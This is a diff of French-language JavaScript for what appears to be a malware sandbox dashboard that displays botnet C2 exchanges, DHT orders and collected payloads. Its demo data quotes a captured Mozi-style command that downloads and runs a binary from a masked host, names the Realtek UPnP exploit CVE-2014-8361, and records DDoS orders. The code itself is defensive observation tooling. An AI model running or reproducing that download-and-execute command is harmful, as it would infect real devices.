+    add(mes,dot(),document.createTextNode(T("banc.bv.etabli","échanges établis : {e}",{e:nb(d.echanges_etablis||0)})));
+    add(mes,dot(),document.createTextNode(T("banc.bv.n_alertes","{n} alerte(s) C2",{n:nb(al.length)})));
+    sum.appendChild(mes);
+    // #4666 Partie B : adhésion RÉELLE à la DHT (V5) — pairs réels joints et activité du maître (ordres reçus).
+    var ad=d.adhesion;
+    if(ad&&(ad.requetes||ad.ordres)){
+      var adl=lfLigne('adh','📡 '+T("banc.bv.adh","Adhésion DHT"),T("banc.bv.adh.pairs","{p} pair(s) réel(s)",{p:nb(ad.pairs||0)}));
+      add(adl,dot(),document.createTextNode(T("banc.bv.adh.req","{n} requête(s) relayée(s)",{n:nb(ad.requetes||0)})));
+      var pt=ad.par_type||{};var det=['get_peers','find_node','ping'].filter(function(k){return pt[k];}).map(function(k){return k+' '+nb(pt[k]);}).join(' · ');
+      if(det)add(adl,dot(),h('span','note',det));
+      if(ad.ordres)add(adl,dot(),document.createTextNode('🛰 '+T("banc.bv.adh.maitre","maître : {n} ordre(s) reçu(s)",{n:nb(ad.ordres)})));
+      sum.appendChild(adl);
+    }
+    add(sum,add(h('div','ouvre'),h('span','ouvrir','▾ '+T("banc.carte.ouvrir","ouvrir l'analyse")),h('span','fermer','▴ '+T("banc.carte.fermer","replier l'analyse"))));
+    c.appendChild(sum);
+    // ---- corps : restitution détaillée (inchangée) ----
+    var co=h('div','corps');c.appendChild(co);
+    co.appendChild(h('div','note',T("banc.bv.dernier","État du DERNIER passage ({t}) — pas de temps réel.",{t:d.horodatage?jour(d.horodatage)+' '+heure(d.horodatage):'—'})));
+    var f=h('div','bv-faits');
     if(fam.nature)f.appendChild(h('span','b',(fam.emoji?fam.emoji+' ':'')+fam.nature+(fam.categorie?' · '+fam.categorie:'')));
     if(d.arch)f.appendChild(h('span','b',T("banc.bv.arch","arch. {a}",{a:masque(d.arch)})));
     f.appendChild(h('span','b',T("banc.bv.c2","{n} C2 actif(s)",{n:nb(d.c2_actifs||0)})));
     f.appendChild(h('span','b',T("banc.bv.etabli","échanges établis : {e}",{e:nb(d.echanges_etablis||0)})));
-    var grp=d.c2||[],ems=[];grp.forEach(function(g){(g.echanges||[]).forEach(function(x){if(x.exploit)ems.push(x.exploit);});});
     if(ems[0])f.appendChild(h('span','b rouge',T("banc.bv.exploit","Exploit : {n}",{n:ems[0].nom+(ems[0].cve&&ems[0].cve.length?' ('+ems[0].cve.join(', ')+')':'')})));
-    c.appendChild(f);
-    var ordre=null;(d.alertes||[]).forEach(function(a){if(a.type==='telechargement'&&!ordre)ordre=a.commande;});
-    if(ordre){var od=h('div','bv-faits');add(od,h('b',null,T("banc.bv.ordre","Ordre relevé")+' :'),h('span','bv-cmd','⛔ '+masque(ordre)),h('span','note',T("banc.bv.nonexec","non exécuté")));c.appendChild(od);}
+    co.appendChild(f);
+    // #4666 Partie B : adhésion DHT réelle — restitution brute (pairs, requêtes par type, activité du maître).
+    if(ad&&(ad.requetes||ad.ordres)){var af=h('div','bv-faits');
+      add(af,h('b',null,'📡 '+T("banc.bv.adh","Adhésion DHT")+' :'),
+          h('span','b',T("banc.bv.adh.pairs","{p} pair(s) réel(s)",{p:nb(ad.pairs||0)})),
+          h('span','b',T("banc.bv.adh.req","{n} requête(s) relayée(s)",{n:nb(ad.requetes||0)})));
+      var ot=ad.ordres_par_type||{};
+      if(ot.atk)add(af,h('span','b rouge','⛔ '+T("banc.bv.adh.atk","{n} ordre(s) DDoS",{n:nb(ot.atk)})));
+      if(ot.maj)add(af,h('span','b','⛔ '+T("banc.bv.adh.maj","{n} mise(s) à jour",{n:nb(ot.maj)})));
+      if(ot.config)add(af,h('span','b',T("banc.bv.adh.config","{n} config",{n:nb(ot.config)})));
+      if(ad.dernier_ordre)add(af,h('span','note',T("banc.bv.adh.dernier","dernier ordre · {t}",{t:jour(ad.dernier_ordre)+' '+heure(ad.dernier_ordre)})));
+      co.appendChild(af);}
+    var ordre=null;al.forEach(function(a){if(a.type==='telechargement'&&!ordre)ordre=a.commande;});
+    if(ordre){var od=h('div','bv-faits');add(od,h('b',null,T("banc.bv.ordre","Ordre relevé")+' :'),h('span','bv-cmd','⛔ '+masque(ordre)),h('span','note',T("banc.bv.nonexec","non exécuté")));co.appendChild(od);}
     // Restitution regroupée PAR C2 distinct : échanges décodés + charges liées (collectée ou demandée non collectée).
-    c.appendChild(h('div','sous-t',T("banc.bv.c2titre","Par C2 distinct ({n})",{n:nb(grp.length)})));
-    if(!grp.length)c.appendChild(h('div','vide',T("banc.bv.aucun_ech","Aucun échange C2 décodé.")));
+    co.appendChild(h('div','sous-t',T("banc.bv.c2titre","Par C2 distinct ({n})",{n:nb(grp.length)})));
+    if(!grp.length)co.appendChild(h('div','vide',T("banc.bv.aucun_ech","Aucun échange C2 décodé.")));
     var ec=h('div','bv-ech');ec.id='bvEch';
     grp.forEach(function(g){var gc=h('div','bv-c2');
       var th=h('div','badges');add(th,h('span','b',bvDest(g)),h('span','b',(g.proto||'tcp')));gc.appendChild(th);
       (g.echanges||[]).forEach(function(x){var ev=h('div','bv-e');
-        var l1=h('div','req');l1.appendChild(h('span','mono',masque(x.requete||'—')));ev.appendChild(l1);
+        var r1=h('div','req');r1.appendChild(h('span','mono',masque(x.requete||x.apercu||'—')));ev.appendChild(r1);
         var bd=h('div','badges');bd.appendChild(h('span','b',x.mode==='relais_tor'?T("banc.bv.mode.relais","relais Tor"):T("banc.bv.mode.sim","simulateur")));
         if(x.exploit)bd.appendChild(h('span','b rouge',(x.exploit.emoji?x.exploit.emoji+' ':'')+x.exploit.nom));
         ev.appendChild(bd);(x.commandes||[]).forEach(function(cmd){ev.appendChild(h('span','bv-cmd','⛔ '+masque(cmd)));});gc.appendChild(ev);});
       (g.charges||[]).forEach(function(ch){gc.appendChild(h('div','bv-charge'+(ch.collectee?' ok':''),bvCharge(ch)));});
       ec.appendChild(gc);});
-    c.appendChild(ec);plier('bvEch',3);
-    if((d.alertes||[]).length){c.appendChild(h('div','sous-t',T("banc.bv.alertes","Flux d'alertes C2")));
-      var al=h('div','bv-al');al.id='bvAl';
-      d.alertes.forEach(function(a){var r=h('div','a');add(r,h('time',null,a.t?jour(a.t)+' '+heure(a.t):'—'),h('span',null,bvIcone(a.type)+' '+bvAlTexte(a)));al.appendChild(r);});
-      c.appendChild(al);plier('bvAl',6);}
+    co.appendChild(ec);plier('bvEch',3);
+    if(al.length){co.appendChild(h('div','sous-t',T("banc.bv.alertes","Flux d'alertes C2")));
+      var ab=h('div','bv-al');ab.id='bvAl';
+      al.forEach(function(a){var r=h('div','a');add(r,h('time',null,a.t?jour(a.t)+' '+heure(a.t):'—'),h('span',null,bvIcone(a.type)+' '+bvAlTexte(a)));ab.appendChild(r);});
+      co.appendChild(ab);plier('bvAl',6);}
     hauteur();}
+  el('bandeauVivant').addEventListener('toggle',function(){hauteur();});
   function bvCharge(ch){var n=masque(ch.nom||'?');
     if(ch.collectee)return '📦 '+T("banc.bv.charge.ok","ce C2 a demandé {n} → charge collectée {s} ({t})",{n:n,s:(ch.sha256||'?').slice(0,12),t:octets(ch.taille)});
     return '📭 '+T("banc.bv.charge.non","ce C2 a demandé {n} → non collectée{r}",{n:n,r:ch.statut?' ('+ch.statut+')':''});}
@@ -901,15 +1175,19 @@
         exploit:{id:'realtek-miniigd-picsdesc',nom:'SDK Realtek miniigd — injection SOAP UPnP (picsdesc.xml)',emoji:'📡',cve:['CVE-2014-8361'],nature:'exploit'},
         commandes:['cd /var/; wget http://<ip>/Mozi.m; chmod +x Mozi.m; ./Mozi.m']}],
       charges:[{nom:'Mozi.m',demandee:true,collectee:true,statut:'tiree',sha256:'3f1c0ddeadbeef',taille:98304}]}],
-    alertes:[{t:'2026-12-08T11:00:09Z',type:'c2',dest:'<ip>',port:52869},
+    alertes:[{t:'2026-12-08T11:00:09Z',type:'propagation',dest:'<ip>',port:52869,nom:'SDK Realtek miniigd — injection SOAP UPnP (picsdesc.xml)',emoji:'📡',n:4},
       {t:'2026-12-08T11:00:09Z',type:'exploit',nom:'SDK Realtek miniigd — injection SOAP UPnP (picsdesc.xml)',cve:['CVE-2014-8361']},
-      {t:'2026-12-08T11:00:09Z',type:'telechargement',commande:'cd /var/; wget http://<ip>/Mozi.m; chmod +x Mozi.m; ./Mozi.m'}]};
-  function bvLire(){if(DEMO){bvRendre(BV_DEMO);return;}
-    lire('pensionnaire/vivant').then(function(r){if(!r||r.__statut)return;bvRendre(r);}).catch(function(){});}
+      {t:'2026-12-08T11:00:09Z',type:'telechargement',commande:'cd /var/; wget http://<ip>/Mozi.m; chmod +x Mozi.m; ./Mozi.m',n:4},
+      {t:'2026-12-08T11:00:12Z',type:'ordre_dht',ordre:'atk',cible:'<ip>:53:udp',signe:true,n:2},
+      {t:'2026-12-08T11:00:14Z',type:'ordre_dht',ordre:'maj',url:'http://<ip>/Mozi.m',signe:false}]};
+  // Le bandeau suit le passage CHOISI dans la liste (BV_SEL) ; sans choix : pensionnaire armé, sinon dernier C2 vivant.
+  var BV_SEL=null;
+  function bvLire(){if(DEMO){bvRendre(BV_DEMO);return;}var sel=BV_SEL;
+    lire('pensionnaire/vivant'+(sel?'?passage='+encodeURIComponent(sel):'')).then(function(r){if(!r||r.__statut||sel!==BV_SEL)return;bvRendre(r);}).catch(function(){});}
 
   // ---------- sélection, direct ----------
   function remiseFlux(){ETAT.st={off:0,texte:'',taille:null};ETAT.so={off:0,texte:''};ETAT.c2=null;ETAT.conv=null;}
-  function choisir(id){arreter();ETAT.sel=id;ETAT.etape=0;ETAT.analyse=null;remiseFlux();
+  function choisir(id){arreter();ETAT.sel=id;if(RE_ID.test(id)){BV_SEL=id;bvLire();}ETAT.etape=0;ETAT.analyse=null;remiseFlux();
     ETAT.direct=!!(ETAT.enCours&&ETAT.enCours.id===id);liste();entete();if(!el('relais').hidden)relaisLire();
     if(DEMO){ETAT.analyse=DEMO_ANALYSE[id]||null;if(ETAT.analyse){ETAT.st.texte=DEMO_STRACE;ETAT.st.off=ETAT.st.taille=DEMO_STRACE.length;}rendreLecteur();groupes();return;}
     lire('passages/'+id+'/analyse').then(function(a){if(ETAT.sel!==id)return;if(a&&!a.__statut)ETAT.analyse=a;groupes();rendreLecteur();
